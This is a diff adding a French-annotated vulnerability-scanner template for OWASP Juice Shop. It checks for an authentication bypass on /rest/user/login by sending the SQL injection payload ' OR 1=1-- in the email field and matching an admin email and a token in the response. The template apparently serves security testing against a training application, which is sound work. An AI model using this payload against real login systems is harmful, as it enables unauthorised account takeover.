@@ -1,0 +1,34 @@
+id: juiceshop-sqli-login-bypass-danbe
+
+info:
+  name: OWASP Juice Shop - Bypass authentification par injection SQL
+  author: equipe-danbe
+  severity: critical
+  description: >
+    Detecte le contournement de l'authentification sur /rest/user/login
+    via une injection SQL classique dans le champ email. Corrige par
+    l'equipe DANBE a partir d'un gabarit invalide propose par l'assistant IA.
+  tags: juiceshop,sqli,auth-bypass,danbe
+
+http:
+  - raw:
+      - |
+        POST /rest/user/login HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+
+        {"email":"' OR 1=1--","password":"x"}
+
+    matchers-condition: and
+    matchers:
+      - type: word
+        part: body
+        words:
+          - "admin@juice-sh.op"
+      - type: word
+        part: body
+        words:
+          - "token"
+      - type: status
+        status:
+          - 200
